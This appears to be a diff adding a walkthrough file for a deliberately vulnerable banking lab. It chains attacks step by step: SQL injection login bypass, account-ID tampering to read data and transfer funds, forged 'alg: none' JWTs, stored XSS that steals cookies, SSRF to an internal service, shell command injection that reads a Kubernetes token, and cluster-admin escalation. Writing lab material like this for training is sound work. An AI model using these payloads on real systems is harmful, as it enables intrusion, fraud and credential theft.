@@ -1,0 +1,62 @@
+apiVersion: vulnlab.dev/v1
+kind: Walkthrough
+labId: meridian-bank
+objectives:
+  - id: foothold
+    hints:
+      - "The login page itself tells you a valid username and password. Sometimes the easiest way in is the one that's handed to you."
+      - "If you want to bypass the password check entirely instead, think about what happens when your username is substituted directly into a SQL query, and how a SQL comment (`--`) could cut the rest of the query off."
+    steps:
+      - text: "The login page shows a demo account in the UI: `casey / hunter2`. That alone gets you a valid customer session."
+      - text: "To bypass auth outright instead: the login form sends your username and password straight into a SQL query with no sanitization. Submit username `admin'--` with any password at all."
+      - text: "The `'--` closes the quoted string early and comments out everything after it, including the password check, so the query just matches the first row with that username."
+      - text: "Either way you get back a JWT. Save it, you'll need it for the next boundary."
+
+  - id: bola
+    hints:
+      - "Your token proves you're logged in, but look at how account data is fetched. Does the server check that the account ID in the URL actually belongs to you?"
+      - "Accounts look sequentially numbered. Try a different ID than your own."
+    steps:
+      - text: "With your token, call `GET /api/accounts/1003` (not your own account id)."
+      - text: "The server returns the account anyway. It checks that you're authenticated, but never checks that this account belongs to you. That's a broken object-level authorization (BOLA/IDOR)."
+      - text: "`GET /api/accounts/1003/transactions` gives you that customer's full transaction history."
+      - text: "To actually move money: `POST /api/transfer` with a body like `{\"from\":1003,\"to\":1001,\"amount\":990000}`. Nothing stops you from naming an account you don't own as the source."
+
+  - id: admin
+    hints:
+      - "Three separate ways in here. Look at how the server verifies your JWT: does it check which signing algorithm was actually used?"
+      - "If that path doesn't work, is the signing secret something you could find elsewhere, or guess?"
+      - "There's also a support ticket feature. What happens if a staff member opens a ticket that contains a script tag?"
+    steps:
+      - text: "Path A, forge an unsigned token: decode your JWT's header and payload (they're just base64). Rebuild the header as `{\"alg\":\"none\",\"typ\":\"JWT\"}`, set `\"role\":\"admin\"` in the payload, base64url-encode both, and join them with dots, leaving the signature segment empty. A working example: `eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOjEsInVzZXJuYW1lIjoiY2FzZXkiLCJyb2xlIjoiYWRtaW4iLCJhY2NvdW50X2lkIjoxMDAxfQ.`"
+      - text: "Send that as your `Authorization: Bearer <token>` header. The server accepts `alg: none` as a valid algorithm, so it trusts the role you put in the payload with no signature at all."
+      - text: "Path B, forge it properly instead: the server's signing secret is `meridian-dev-secret-change-me`. If you have a JWT library handy, sign your own HS256 token with `role: admin` using that exact secret."
+      - text: "Path C, stored XSS: open a support ticket (`POST /api/support/tickets`) whose body is `<script>...</script>` that sends `document.cookie` or the page's stored token to a listener you control inside the lab network. When staff open the agent inbox, it runs in their session."
+      - text: "Whichever path you used, confirm it by calling `GET /api/admin/users` with your admin token. It returns every user including plaintext passwords, which is itself a second finding worth noting."
+
+  - id: ssrf
+    hints:
+      - "You're admin now. Look for any admin feature that fetches a URL on the server's behalf. What else is on this network that isn't reachable from outside?"
+    steps:
+      - text: "As admin, call `POST /api/webhooks/test` with a JSON body like `{\"url\":\"http://ledger:9000/internal/config\"}`."
+      - text: "This endpoint does a server-side fetch of whatever URL you give it and returns the response. The `ledger` service has no public port, so this is the only way to reach it: Server-Side Request Forgery."
+      - text: "The response is the ledger's full environment, including its JWT secret and Postgres credentials, retroactively confirming Path B from the previous objective."
+
+  - id: rce
+    hints:
+      - "You can now reach the ledger through the webhook relay. Does it have any endpoint that builds a shell command from something you control?"
+    steps:
+      - text: "The ledger has a `/internal/report` endpoint that takes a report `name` and runs it through a shell command."
+      - text: "Chain it through the SSRF relay: `POST /api/webhooks/test` with `{\"url\":\"http://ledger:9000/internal/report\",\"method\":\"POST\",\"body\":{\"name\":\"x\\\"; id #\"}}`."
+      - text: "The quote and semicolon break out of the intended command and run `id` afterward. The relay's response body will include its output."
+      - text: "Replace `id` with `cat /var/run/secrets/kubernetes.io/serviceaccount/token` to read the ledger pod's Kubernetes ServiceAccount token. You now have code execution in the ledger pod."
+
+  - id: cluster-admin
+    hints:
+      - "This objective needs a real Kubernetes cluster underneath the lab, which vulnlab's local Docker mode doesn't provide yet. It documents the intended path for when that substrate exists."
+    steps:
+      - text: "With the stolen ServiceAccount token from the `rce` objective, authenticate to the cluster API at `https://kubernetes.default.svc`."
+      - text: "That token belongs to `ledger-sa`, which is over-permissioned: cluster-wide `secrets: get/list`, `pods: create/exec`, and `serviceaccounts/token: create`."
+      - text: "`kubectl get secrets --all-namespaces` (using the token) dumps every namespace's credentials."
+      - text: "For full control, use `pods: create` to schedule a pod mounting a more privileged ServiceAccount, or a hostPath/privileged pod to break out to the node, or use `serviceaccounts/token create` to mint a token for a more privileged account directly. Any of these gets you cluster-admin."
+      - text: "Proof of completion is a write, not just a read, because `ledger-sa` can already read secrets: create a ConfigMap in `kube-system`, for example `kubectl create configmap meridian-pwned -n kube-system --from-literal=session=<SESSION_ID>`."
